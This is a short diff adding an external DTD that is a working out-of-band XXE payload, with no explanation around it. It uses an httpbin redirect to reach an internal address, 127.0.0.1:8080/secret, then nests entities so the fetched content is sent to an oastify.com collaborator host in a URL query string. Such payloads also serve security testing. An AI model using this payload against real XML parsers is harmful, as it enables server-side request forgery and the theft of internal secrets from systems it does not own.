@@ -1,0 +1,4 @@
+<!ENTITY % internal SYSTEM "https://httpbin.org/redirect-to?url=http%3A%2F%2F127.0.0.1%3A8080%2Fsecret">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://r1t6l6fgr480qqs4flvdjc23gumlaiy7.oastify.com/exfil?d=%internal;'>">
+%eval;
+%exfil;
